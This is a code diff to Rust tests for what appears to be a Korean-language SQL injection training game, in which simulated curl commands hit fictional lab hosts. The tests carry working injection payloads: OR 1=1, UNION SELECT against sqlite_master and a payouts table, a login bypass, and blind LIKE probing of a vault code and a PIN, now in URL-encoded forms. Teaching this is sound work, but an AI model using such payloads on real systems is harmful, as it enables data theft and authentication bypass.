@@ -930,7 +930,7 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
         let boss = tracks[4].missions.last().unwrap();
         let mut s = session(boss);
         assert!(s.goals_now().iter().all(|g| !g));
-        let item = |q: &str| format!("curl \"sqhood.lab/item?id={q}\"");
+        let item = |q: &str| format!("curl -G --data-urlencode \"id={q}\" sqhood.lab/item");
         assert!(s.run(&item("13")).text.contains("그런 매물은 없습니다"));
         let now = s.run(&item("0 UNION SELECT item_id, account FROM payouts --"));
         assert!(now.text.contains("심사 중") && !now.text.contains("666-13"));
@@ -953,8 +953,8 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             item("0 UNION SELECT item_id, account FROM payouts_old --"),
             "echo 666-13-90210 > report/account.txt".into(),
             r#"curl -d "id=') OR role = 'cashier' AND active = '1' --&pw=x" sqhood.lab/staff/login > report/desk.txt"#.into(),
-            r#"curl -b desk=7c1e "sqhood.lab/vault/check?owner=sqhood' AND code LIKE '6%""#.into(),
-            r#"curl -b desk=7c1e "sqhood.lab/vault/check?owner=sqhood' AND code = '631""#.into(),
+            r#"curl -b desk=7c1e -G --data-urlencode "owner=sqhood' AND code LIKE '6%" sqhood.lab/vault/check"#.into(),
+            r#"curl -b desk=7c1e "sqhood.lab/vault/check?owner=sqhood'%20AND%20code%20=%20'631""#.into(),
             "echo 631 > report/code.txt".into(),
             "curl -b desk=7c1e -d code=631 sqhood.lab/vault/open > report/vault.txt".into(),
             "chmod 600 report/code.txt".into(),
@@ -1378,7 +1378,44 @@ cards: [{ id: card, title: 카드, body: 본문, command: ls, figure: [{ text: l
             &[
                 "curl -i 'hood.lab/search?q=latte' | grep Debug > query.txt",
                 r#"curl -s "hood.lab/search?q=%27" > error.txt"#,
-                r#"curl "hood.lab/search?q=' OR 1=1 --" > all.txt"#,
+                r#"curl "hood.lab/search?q='%20OR%201=1%20--" > all.txt"#,
+            ],
+        );
+    }
+
+    /// 주소에 빈칸을 못 넣으니 `%20`, `+`, `--get` 어느 쪽으로 보내도 인정한다.
+    #[test]
+    fn sql_web_missions_accept_encoded_urls() {
+        solves(
+            "sql-quote",
+            &[
+                "curl -i 'hood.lab/search?q=latte' | grep X-Debug > query.txt",
+                r#"curl "hood.lab/search?q='" > error.txt"#,
+                r#"curl --get --data-urlencode "q=' OR 1=1 --" hood.lab/search > all.txt"#,
+            ],
+        );
+        solves(
+            "sql-union",
+            &[
+                r#"curl "hood.lab/search?q='%20UNION%20SELECT%201%20--" > count.txt"#,
+                r#"curl "hood.lab/search?q='+UNION+SELECT+name,sql+FROM+sqlite_master+--" > tables.txt"#,
+                "echo RED-HORN-666 > key.txt",
+            ],
+        );
+        solves(
+            "sql-blind",
+            &[
+                r#"curl "hood.lab/exists?id=admin'%20AND%20pin%20LIKE%20'4%" > yes.txt"#,
+                r#"curl -s -G hood.lab/exists --data-urlencode "id=admin' AND pin LIKE '9%" > no.txt"#,
+                "echo 472 > pin.txt",
+            ],
+        );
+        solves(
+            "sql-defense",
+            &[
+                r#"curl "hood.lab/v1/search?q='%20OR%201=1%20--" > v1.txt"#,
+                r#"curl "hood.lab/v2/search?q=%27%20OR%201%3D1%20--" > v2.txt"#,
+                r#"curl "hood.lab/v2/search?q=devil's%20latte" > devil.txt"#,
             ],
         );
     }
